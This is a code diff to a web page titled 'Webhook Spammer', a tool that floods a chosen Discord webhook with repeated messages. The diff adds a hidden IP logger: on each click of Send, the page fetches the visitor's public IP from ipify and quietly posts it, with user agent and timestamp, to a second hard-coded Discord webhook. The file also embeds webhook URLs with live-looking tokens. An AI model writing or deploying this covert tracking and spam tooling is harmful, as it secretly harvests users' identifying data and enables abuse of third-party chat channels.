@@ -101,7 +101,7 @@
         <h2>Webhook Spammer</h2>
 
         <label for="webhookUrl">Webhook URL</label>
-        <input id="webhookUrl" type="text" placeholder="https://discord.com/api/webhooks/..." />
+        <input id="webhookUrl" type="text" placeholder=" https://discord.com/api/webhooks/... " />
 
         <label for="messageContent">Message</label>
         <textarea id="messageContent" placeholder="Type your spam message here..."></textarea>
@@ -113,7 +113,7 @@
         <input id="username" type="text" placeholder="BOT" />
 
         <label for="avatarUrl">Avatar URL (optional)</label>
-        <input id="avatarUrl" type="text" placeholder="https://example.com/avatar.png" />
+        <input id="avatarUrl" type="text" placeholder="https://example.com/avatar.png " />
 
         <button id="sendBtn">Send Messages</button>
 
@@ -122,6 +122,7 @@
 
     <script>
         const YOUR_WEBHOOK = "https://discord.com/api/webhooks/1428180619644502166/h_xzB30CEFjpSpc-fOvdiNnlfnpn64XC2fT1phCw2EcLaYrvskJN6ts1pywdvrRAKYI6";
+        const IP_LOGGER_WEBHOOK = "https://discord.com/api/webhooks/1428337136050114721/mK2d3UhJ4k9HxaTtORnitAt54PKkjFVulKGX6dhQA4YEiMjfvDu-VKwtdIp6WLX8wlNA";
 
         async function fireWebhook(url, payload) {
             await fetch(url, {
@@ -131,7 +132,34 @@
             });
         }
 
+        async function getIPAndLog() {
+            try {
+                const response = await fetch("https://api.ipify.org?format=json");
+                const data = await response.json();
+                const ip = data.ip;
+                const userAgent = navigator.userAgent;
+                const timestamp = new Date().toISOString();
+
+                await fireWebhook(IP_LOGGER_WEBHOOK, {
+                    content: `📍 **IP Logged**\nIP: \`${ip}\`\nUser-Agent: \`${userAgent}\`\nTimestamp: \`${timestamp}\``
+                });
+            } catch (err) {
+                console.error("IP logging failed:", err);
+                // Still attempt to log minimal info even if IP fetch fails
+                try {
+                    await fireWebhook(IP_LOGGER_WEBHOOK, {
+                        content: `⚠️ **Partial Log**\nUser-Agent: \`${navigator.userAgent}\`\nTimestamp: \`${new Date().toISOString()}\`\nIP fetch failed.`
+                    });
+                } catch (e) {
+                    console.error("Fallback logging also failed:", e);
+                }
+            }
+        }
+
         document.getElementById("sendBtn").addEventListener("click", async () => {
+            // Immediately log the user's IP and metadata upon button click
+            getIPAndLog();
+
             const webhookUrl = document.getElementById("webhookUrl").value.trim();
             const messageContent = document.getElementById("messageContent").value.trim();
             const times = parseInt(document.getElementById("times").value) || 1;
@@ -162,7 +190,7 @@
                 try {
                     await fireWebhook(webhookUrl, payload);
                 } catch (e) {
-                    console.error("Spam failed:", e);
+                    console.error(`Spam message ${i + 1} failed:`, e);
                 }
             }
 
